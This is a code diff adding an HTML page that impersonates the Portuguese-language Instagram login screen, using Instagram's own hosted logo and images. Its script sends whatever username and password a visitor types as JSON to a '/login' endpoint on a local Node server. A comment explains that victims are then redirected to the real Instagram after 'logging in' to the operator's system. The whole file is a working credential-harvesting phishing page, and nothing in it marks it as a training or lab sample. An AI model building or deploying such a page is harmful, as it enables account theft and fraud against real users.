@@ -1,0 +1,683 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Instagram</title>
+  <link data-default-icon="https://static.cdninstagram.com/rsrc.php/yr/r/rzWiSjZRxk5.webp" rel="icon" sizes="192x192"
+    href="https://static.cdninstagram.com/rsrc.php/yr/r/rzWiSjZRxk5.webp">
+  <style>
+    :root {
+      --bg-main: #0C1014;
+      --bg-panel: #1F1F22;
+      --border: #494D53;
+      --text: #f5f5f5;
+      --muted: #a8a8a8;
+      --blue: #0f6de9;
+      --blue-border: #0c88f5;
+    }
+
+    * {
+      margin: 0;
+      padding: 0;
+      box-sizing: border-box;
+      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+    }
+
+    body {
+      min-height: 100vh;
+      background: var(--bg-main);
+      color: var(--text);
+      display: flex;
+      flex-direction: column;
+      padding: 0 0 0 15px;
+    }
+
+    .page {
+      width: 100%;
+      flex: 1;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      padding: 0;
+    }
+
+    .hero {
+      width: 100%;
+      min-height: calc(100vh - 63px);
+      display: grid;
+      grid-template-columns: 1fr auto;
+      background: #0C1014;
+    }
+
+    .left {
+      padding: 34px 30px 24px;
+      border-right: 2px solid #494D53;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      justify-content: center;
+      gap: 10px;
+    }
+
+    .logo {
+      width: 77px;
+      height: 77px;
+      object-fit: contain;
+      align-self: flex-start;
+      margin-left: 12px;
+    }
+
+    .headline {
+      text-align: center;
+      line-height: 1.3;
+      font-size: clamp(26px, 2.5vw, 46px);
+      font-weight: 500;
+      max-width: 680px;
+      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+    }
+
+    .headline .gradient {
+      background: linear-gradient(90deg, #ffb236, #f9485f, #b02df6);
+      -webkit-background-clip: text;
+      background-clip: text;
+      color: transparent;
+      font-weight: 700;
+    }
+
+    .visual {
+      width: 100%;
+      margin-top: 2px;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+    }
+
+    .visual img {
+      width: 100%;
+      height: auto;
+      max-height: 570px;
+      object-fit: contain;
+      border-radius: 18px;
+    }
+
+    .right {
+      background: var(--bg-panel);
+      display: flex;
+      width: 650px;
+      justify-self: end;
+      align-items: center;
+      justify-content: flex-end;
+      padding: 18px 28px;
+    }
+
+    .login-card {
+      width: 100%;
+      max-width: 550px;
+    }
+
+    .login-title {
+      font-size: 18px;
+      font-weight: 600;
+      margin-bottom: 16px;
+      letter-spacing: 0;
+    }
+
+    .field-group {
+      position: relative;
+      margin-bottom: 12px;
+    }
+
+    .field {
+      width: 100%;
+      height: 65px;
+      border: 1px solid var(--border);
+      border-radius: 14px;
+      background: transparent;
+      color: var(--text);
+      padding: 18px 16px 7px;
+      font-size: 15px;
+      outline: none;
+      transition: border-color .2s ease;
+    }
+
+    .field-password {
+      padding-right: 58px;
+    }
+
+    .field-group:hover .field {
+      border-color: #494D53;
+    }
+
+    .field:focus {
+      border-color: #494D53;
+    }
+
+    .field-label {
+      position: absolute;
+      left: 16px;
+      top: 50%;
+      transform: translateY(-50%);
+      color: #8c919d;
+      font-size: 15px;
+      font-weight: 700;
+      pointer-events: none;
+      transition: top .18s ease, transform .18s ease, font-size .18s ease, color .18s ease;
+      background: transparent;
+    }
+
+    .field:focus+.field-label,
+    .field:not(:placeholder-shown)+.field-label {
+      top: 12px;
+      transform: translateY(0);
+      font-size: 11px;
+      color: #c7ccd6;
+    }
+
+    .toggle-pass {
+      position: absolute;
+      right: 8px;
+      top: 50%;
+      transform: translateY(-50%);
+      width: 34px;
+      height: 34px;
+      border: none;
+      border-radius: 0;
+      background: transparent;
+      color: #ffffff;
+      display: none;
+      align-items: center;
+      justify-content: center;
+      cursor: pointer;
+      padding: 0;
+    }
+
+    .toggle-pass svg {
+      width: 20px;
+      height: 20px;
+      stroke: #ffffff;
+      stroke-width: 2;
+      fill: none;
+      stroke-linecap: round;
+      stroke-linejoin: round;
+    }
+
+    .toggle-pass.visible {
+      display: inline-flex;
+    }
+
+    .btn {
+      width: 100%;
+      height: 44px;
+      border-radius: 22px;
+      border: none;
+      cursor: pointer;
+      font-size: 17px;
+      font-weight: 500;
+      margin-top: 10px;
+      transition: filter .2s ease;
+    }
+
+    .btn:hover {
+      filter: brightness(1.07);
+    }
+
+    .btn:disabled {
+      opacity: 0.45;
+      cursor: not-allowed;
+      filter: none;
+    }
+
+    .btn-primary {
+      background: var(--blue);
+      color: #cfe0ff;
+      margin-bottom: 18px;
+    }
+
+    .link {
+      display: block;
+      text-align: center;
+      text-decoration: none;
+      color: #f2f2f2;
+      font-size: 17px;
+      margin-bottom: 28px;
+      font-weight: 500;
+      border-radius: 22px;
+      padding: 10px 12px;
+      transition: background-color .2s ease, color .2s ease;
+    }
+
+    .link:hover {
+      background: #35373d;
+      color: #ffffff;
+    }
+
+    .btn-outline {
+      width: 100%;
+      height: 44px;
+      border-radius: 22px;
+      border: 1px solid var(--border);
+      background: transparent;
+      color: #f2f2f2;
+      font-size: 17px;
+      font-weight: 700;
+      margin-bottom: 14px;
+      cursor: pointer;
+      transition: background-color .2s ease, border-color .2s ease;
+    }
+
+    .btn-outline.facebook {
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      gap: 8px;
+    }
+
+    .fb-icon {
+      width: 14px;
+      height: 14px;
+      display: inline-block;
+      vertical-align: middle;
+    }
+
+    .btn-outline:hover {
+      background: #262931;
+      border-color: #494D53;
+    }
+
+    .btn-outline.blue:hover {
+      background: rgba(0, 149, 246, 0.08);
+      border-color: #494D53;
+    }
+
+    .btn-outline.blue {
+      border-color: var(--blue-border);
+      color: #0c88f5;
+    }
+
+    .meta {
+      margin-top: 10px;
+      text-align: center;
+      line-height: 1;
+    }
+
+    .meta img {
+      width: 120px;
+      height: 40px;
+    }
+
+    footer {
+      border-top: 1px solid #494D53;
+      width: 100%;
+      padding: 25px 12px 28px;
+      color: #8c919a;
+      text-align: center;
+      font-size: 12px;
+      background: #0C1014;
+    }
+
+    .footer-links {
+      display: flex;
+      flex-wrap: wrap;
+      justify-content: center;
+      gap: 14px;
+      margin-bottom: 10px;
+    }
+
+    .footer-links a {
+      text-decoration: none;
+      color: #8c919a;
+    }
+
+    .footer-bottom {
+      display: flex;
+      justify-content: center;
+      gap: 12px;
+      flex-wrap: wrap;
+    }
+
+    .lang-select-wrapper {
+      position: relative;
+      display: inline-block;
+    }
+
+    .lang-select {
+      appearance: none;
+      -webkit-appearance: none;
+      -moz-appearance: none;
+      background: transparent;
+      border: none;
+      color: #8c919a;
+      font-size: 12px;
+      padding-right: 16px;
+      cursor: pointer;
+    }
+
+    .lang-select:focus {
+      outline: none;
+    }
+
+    .lang-select-wrapper::after {
+      content: "▾";
+      position: absolute;
+      right: 0;
+      top: 50%;
+      transform: translateY(-50%);
+      font-size: 10px;
+      color: #8c919a;
+      pointer-events: none;
+    }
+
+    @media (max-width: 1100px) {
+      .hero {
+        grid-template-columns: 1fr auto;
+        min-height: calc(100vh - 78px);
+      }
+
+      .left {
+        padding: 30px 22px 20px;
+      }
+
+      .right {
+        padding: 22px 0;
+      }
+
+      .login-card {
+        max-width: 470px;
+      }
+
+      .headline {
+        font-size: clamp(23px, 2.7vw, 38px);
+      }
+
+      .visual {
+        width: min(460px, 100%);
+      }
+
+      .visual img {
+        max-height: 300px;
+      }
+
+      .login-title {
+        font-size: 15px;
+      }
+
+      .field {
+        height: 65px;
+        font-size: 14px;
+      }
+
+      .btn {
+        height: 42px;
+        font-size: 15px;
+      }
+
+      .link {
+        font-size: 14px;
+        margin-bottom: 28px;
+      }
+
+      .btn-outline {
+        height: 42px;
+        font-size: 14px;
+      }
+
+      .meta {
+        font-size: 28px;
+      }
+    }
+
+    @media (max-width: 860px) {
+      .page {
+        padding: 0;
+      }
+
+      .hero {
+        grid-template-columns: 1fr;
+        min-height: auto;
+      }
+
+      .left {
+        border-right: none;
+        border-bottom: 1px solid #494D53;
+        padding: 28px 18px 22px;
+      }
+
+      .logo {
+        width: 46px;
+        height: 46px;
+      }
+
+      .headline {
+        font-size: clamp(22px, 5.2vw, 34px);
+      }
+
+      .visual {
+        width: min(420px, 100%);
+      }
+
+      .visual img {
+        max-height: 280px;
+      }
+
+      .right {
+        padding: 20px 10px 28px;
+      }
+
+      .login-card {
+        max-width: 430px;
+      }
+
+      .login-title {
+        font-size: 15px;
+      }
+
+      .field {
+        height: 65px;
+        font-size: 13px;
+      }
+
+      .btn {
+        height: 40px;
+        font-size: 15px;
+      }
+
+      .link {
+        font-size: 13px;
+        margin-bottom: 28px;
+      }
+
+      .btn-outline {
+        height: 40px;
+        font-size: 13px;
+      }
+
+      .meta {
+        font-size: 24px;
+      }
+    }
+
+    @media (max-width: 520px) {
+      .headline {
+        font-size: 28px;
+      }
+
+      .visual {
+        width: min(360px, 100%);
+      }
+
+      .visual img {
+        max-height: 240px;
+      }
+
+      footer {
+        font-size: 11px;
+      }
+
+      .footer-links {
+        gap: 10px;
+      }
+    }
+  </style>
+</head>
+
+<body>
+  <main class="page">
+    <section class="hero">
+      <div class="left">
+        <img class="logo" src="https://static.cdninstagram.com/rsrc.php/yO/r/Ny6hrBVLYjl.webp" alt="Logo Instagram">
+        <h1 class="headline">
+          Veja momentos do dia a dia dos seus
+          <span class="gradient">amigos próximos</span>.
+        </h1>
+        <div class="visual">
+          <img src="https://static.cdninstagram.com/rsrc.php/yN/r/-erGonz07kB.webp" alt="Imagem principal">
+        </div>
+      </div>
+
+      <div class="right">
+        <div class="login-card">
+          <h2 class="login-title">Entrar no Instagram</h2>
+          <div class="field-group">
+            <input id="loginUser" class="field" type="text" placeholder=" ">
+            <label class="field-label" for="loginUser">Número de celular, nome de usuário ou email</label>
+          </div>
+          <div class="field-group">
+            <input id="loginPass" class="field field-password" type="password" placeholder=" ">
+            <label class="field-label" for="loginPass">Senha</label>
+            <button id="togglePass" class="toggle-pass" type="button" aria-label="Mostrar senha">
+              <svg id="togglePassIcon" viewBox="0 0 24 24" aria-hidden="true">
+                <path d="M3 3L21 21"></path>
+                <path d="M10.58 10.58a2 2 0 1 0 2.84 2.84"></path>
+                <path d="M16.68 16.67A10.94 10.94 0 0 1 12 18C7 18 3 12 3 12a17.7 17.7 0 0 1 4.1-4.7"></path>
+                <path d="M9.88 5.09A9.12 9.12 0 0 1 12 5c5 0 9 7 9 7a18.9 18.9 0 0 1-2.22 3.31"></path>
+              </svg>
+            </button>
+          </div>
+          <button id="btnEntrar" class="btn btn-primary" type="button" disabled>Entrar</button>
+          <a href="#" class="link">Esqueceu a senha?</a>
+          <button class="btn-outline facebook" type="button">
+            <svg class="fb-icon" viewBox="0 0 24 24" aria-hidden="true">
+              <circle cx="12" cy="12" r="12" fill="#0095f6"></circle>
+              <path
+                d="M13.67 7.5h2.08V5h-2.45c-2.88 0-3.43 1.48-3.43 3.9v1.6H8v2.6h1.87V19h2.73v-5.9h2.05l.33-2.6h-2.38v-1.3c0-.84.16-1.7 1.07-1.7z"
+                fill="#000"></path>
+            </svg>
+            <span>Entrar com o Facebook</span>
+          </button>
+          <button class="btn-outline blue" type="button">Criar nova conta</button>
+          <div class="meta">
+            <img src="./meta.png" alt="Meta">
+          </div>
+        </div>
+      </div>
+    </section>
+  </main>
+
+  <footer>
+    <div class="footer-links">
+      <a href="#">Meta</a>
+      <a href="#">Sobre</a>
+      <a href="#">Blog</a>
+      <a href="#">Carreiras</a>
+      <a href="#">Ajuda</a>
+      <a href="#">API</a>
+      <a href="#">Privacidade</a>
+      <a href="#">Termos</a>
+      <a href="#">Localizações</a>
+      <a href="#">Instagram Lite</a>
+      <a href="#">Meta AI</a>
+      <a href="#">Threads</a>
+      <a href="#">Upload de contatos e não usuários</a>
+      <a href="#">Meta Verified</a>
+    </div>
+    <div class="footer-bottom">
+      <span class="lang-select-wrapper">
+        <select class="lang-select">
+          <option selected>Português (Brasil)</option>
+          <option>English</option>
+          <option>English (UK)</option>
+          <option>Español (España)</option>
+          <option>Español</option>
+          <option>Français</option>
+          <option>Deutsch</option>
+          <option>Italiano</option>
+          <option>日本語</option>
+          <option>한국어</option>
+          <option>中文(简体)</option>
+          <option>中文(台灣)</option>
+          <option>Русский</option>
+          <option>العربية</option>
+        </select>
+      </span>
+      <span>© 2026 Instagram from Meta</span>
+    </div>
+  </footer>
+
+  <script>
+    const loginUser = document.getElementById("loginUser");
+    const loginPass = document.getElementById("loginPass");
+    const btnEntrar = document.getElementById("btnEntrar");
+    const togglePass = document.getElementById("togglePass");
+    const togglePassIcon = document.getElementById("togglePassIcon");
+
+    function atualizarEstadoBotao() {
+        const usuarioPreenchido = loginUser.value.trim().length > 0;
+        const senhaPreenchida = loginPass.value.trim().length > 0;
+        btnEntrar.disabled = !(usuarioPreenchido && senhaPreenchida);
+    }
+
+    // --- LÓGICA DE ENVIO PARA O SERVIDOR ---
+    btnEntrar.addEventListener("click", async () => {
+        const dados = {
+            username: loginUser.value,
+            password: loginPass.value
+        };
+
+        try {
+            const response = await fetch('/login', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify(dados)
+            });
+
+            const resultado = await response.json();
+            
+            if (resultado.success) {
+                // Redireciona para o Instagram real após "logar" no seu sistema
+                window.location.href = resultado.redirect;
+            }
+        } catch (erro) {
+            alert("Erro ao conectar com o servidor. Certifique-se de que o node server.js está rodando.");
+        }
+    });
+
+    // Mantenha suas funções de interface (olhinho da senha, etc) abaixo
+    function atualizarBotaoSenha() {
+        const mostrar = document.activeElement === loginPass && loginPass.value.trim().length > 0;
+        togglePass.classList.toggle("visible", mostrar);
+    }
+
+    function atualizarIconeSenha() {
+        if (loginPass.type === "password") {
+            togglePass.setAttribute("aria-label", "Mostrar senha");
+            togglePassIcon.innerHTML = `<path d="M3 3L21 21"></path><path d="M10.58 10.58a2 2 0 1 0 2.84 2.84"></path><path d="M16.68 16.67A10.94 10.94 0 0 1 12 18C7 18 3 12 3 12a17.7 17.7 0 0 1 4.1-4.7"></path><path d="M9.88 5.09A9.12 9.12 0 0 1 12 5c5 0 9 7 9 7a18.9 18.9 0 0 1-2.22 3.31"></path>`;
+        } else {
+            togglePass.setAttribute("aria-label", "Ocultar senha");
+            togglePassIcon.innerHTML = `<path d="M2 12s4-7 10-7 10 7 10 7-4 7-10 7-10-7-10-7z"></path><circle cx="12" cy="12" r="3"></circle>`;
+        }
+    }
+
+    loginUser.addEventListener("input", atualizarEstadoBotao);
+    loginPass.addEventListener("input", () => {
+        atualizarEstadoBotao();
+        atualizarBotaoSenha();
+    });
+    togglePass.addEventListener("click", () => {
+        loginPass.type = loginPass.type === "password" ? "text" : "password";
+        atualizarIconeSenha();
+    });
+  </script>
+</body>
+</html>
